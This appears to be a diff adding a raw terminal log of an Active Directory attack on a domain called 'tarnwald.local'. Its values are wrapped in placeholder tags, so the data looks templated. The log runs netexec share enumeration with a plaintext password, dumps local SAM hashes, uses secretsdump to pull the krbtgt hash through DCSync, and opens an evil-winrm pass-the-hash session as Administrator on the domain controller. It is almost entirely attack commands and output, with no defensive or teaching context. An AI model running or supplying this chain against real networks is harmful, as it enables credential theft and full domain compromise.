@@ -1,0 +1,18 @@
+$ nxc smb [[ipv4_cidr:10.52.8.0/24]] -u [[username:l.ebenhoch]] -p '[[secret:Herbstlaub#26]]' --shares
+SMB         [[ipv4:10.52.8.10]]      445    [[hostname:DC01]]             [*] Windows Server 2022 Build 20348 x64 (name:[[hostname:DC01]]) (domain:[[domain:tarnwald.local]]) (signing:True) (SMBv1:False)
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          [*] Windows Server 2019 Build 17763 x64 (name:[[hostname:FILER02]]) (domain:[[domain:tarnwald.local]]) (signing:False) (SMBv1:False)
+SMB         [[ipv4:10.52.8.10]]      445    [[hostname:DC01]]             [+] [[ad_account:tarnwald.local\l.ebenhoch]]:[[secret:Herbstlaub#26]]
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          [+] [[ad_account:tarnwald.local\l.ebenhoch]]:[[secret:Herbstlaub#26]] (Pwn3d!)
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          Share           Permissions     Remark
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          ADMIN$          READ,WRITE      Remote Admin
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          C$              READ,WRITE      Default share
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          IPC$            READ            Remote IPC
+$ nxc smb [[ipv4:10.52.8.23]] -u [[username:l.ebenhoch]] -p '[[secret:Herbstlaub#26]]' --sam
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          [*] Dumping SAM hashes
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          Administrator:500:aad3b435b51404eeaad3b435b51404ee:[[hash:5fbc3d5fec8206a30f4b6c473d68ae76]]:::
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          [[username:helpdesk_og2]]:1001:aad3b435b51404eeaad3b435b51404ee:[[hash:c39f2beb3d2ec06a62cb887fb391dee0]]:::
+SMB         [[ipv4:10.52.8.23]]      445    [[hostname:FILER02]]          [+] Added 2 SAM hashes to the database
+$ secretsdump.py '[[domain:TARNWALD]]/[[username:svc_backup]]:[[secret:Bkp!2019tarn]]@[[ipv4:10.52.8.10]]' -just-dc-user krbtgt
+Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:[[hash:8846f7eaee8fb117ad06bdd830b7586c]]:::
+$ evil-winrm -i [[ipv4:10.52.8.10]] -u Administrator -H [[hash:5fbc3d5fec8206a30f4b6c473d68ae76]]
